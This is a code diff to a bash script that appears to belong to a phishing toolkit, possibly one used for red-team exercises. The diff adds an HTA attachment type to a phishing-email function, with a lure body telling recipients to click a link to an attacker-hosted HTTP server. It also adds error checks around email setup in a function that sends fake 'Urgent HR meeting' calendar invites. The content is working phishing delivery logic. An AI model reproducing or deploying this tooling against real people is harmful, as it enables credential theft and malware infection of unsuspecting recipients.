@@ -149,8 +149,15 @@ send_phishing_email() {
     elif [[ "$attachment_type" == "ods" ]]; then
         generate_ods
         attach_type_option="--attach-type application/vnd.oasis.opendocument.spreadsheet"
+    elif [[ "$attachment_type" == "hta" ]]; then
+        generate_hta
+        echo "Please click here http://$http_ip:$http_port/$attachment to download the attachment." > email_body.txt
+        attach_type_option="--attach-type application/hta"
     fi
-    initialize_phising_email
+    if ! initialize_phising_email; then
+        echo "Failed to initialize phishing email."
+        return 1
+    fi
     if [[ ! -f email_body.txt ]]; then
         echo "Creating email body file."
         echo "Hey!" > email_body.txt
@@ -392,7 +399,11 @@ run_send_phising_calendar_invite() {
         email_header="Subject: Urgent HR meeting"
         echo "Email header is not set. Using default: $email_header"
     fi
-    initialize_phising_email
+    if ! initialize_phising_email; then
+        echo "Failed to initialize phishing email."
+        return 1
+    fi
+
     local smtp_authentication=""
     if [[ ! -z "$smtp_username" ]] && [[ ! -z "$smtp_password" ]]; then
         smtp_authentication="--auth LOGIN --auth-user $smtp_username --auth-password $smtp_password"
